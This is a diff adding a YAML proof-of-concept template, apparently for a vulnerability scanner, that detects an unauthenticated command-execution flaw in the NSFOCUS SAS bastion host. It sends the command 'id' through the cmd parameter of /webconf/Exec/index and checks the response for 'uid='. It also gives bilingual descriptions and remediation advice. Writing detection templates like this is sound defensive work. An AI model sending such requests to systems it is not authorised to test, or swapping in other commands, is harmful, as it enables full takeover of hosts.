@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0513
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /webconf/Exec/index?cmd=id
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 通过 Exec 接口执行只读命令 id，验证是否未鉴权回显命令输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: uid=\d+
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: NSFOCUS
+Tech:
+  - nsfocus
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 绿盟SAS堡垒机 webconf/Exec 命令执行
+    Description: |-
+      绿盟 SAS 安全审计系统（堡垒机）的 /webconf/Exec/index 接口未鉴权，cmd 参数直接作为
+      系统命令执行并回显输出，未认证攻击者即可完全控制主机。
+      （**命令回显判定**）：GET ?cmd=id 的响应命中 uid=数字（id 输出）即判定。
+      已知边界：Exec 接口不回显输出的版本漏报；uid= 字样偶现于其它页面时需人工复核上下文；
+      id 为只读命令。
+    Solution: 升级绿盟 SAS 到官方修复版本；Exec 接口下线或增加鉴权；堡垒机管理端不对外网开放。
+    AffectedProducts: 绿盟 SAS 安全审计系统（堡垒机）
+  en:
+    Name: NSFOCUS SAS webconf/Exec Command Execution
+    Description: |-
+      The /webconf/Exec/index endpoint of the NSFOCUS SAS audit system (bastion host) is
+      unauthenticated and executes the cmd parameter as a system command with output echoed — an unauthenticated
+      attacker gains full host control.
+      Judgment basis (**command echo judgment**): a GET ?cmd=id response matching uid=<digits> (id output)
+      confirms it.
+      Known limitations: versions without output echo miss; an occasional uid= on other pages needs manual
+      context review; id is read-only.
+    Solution: Upgrade NSFOCUS SAS to the official fixed version; retire or authenticate the Exec endpoint; keep the management interface off the public internet.
+    AffectedProducts: NSFOCUS SAS security audit system (bastion host)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
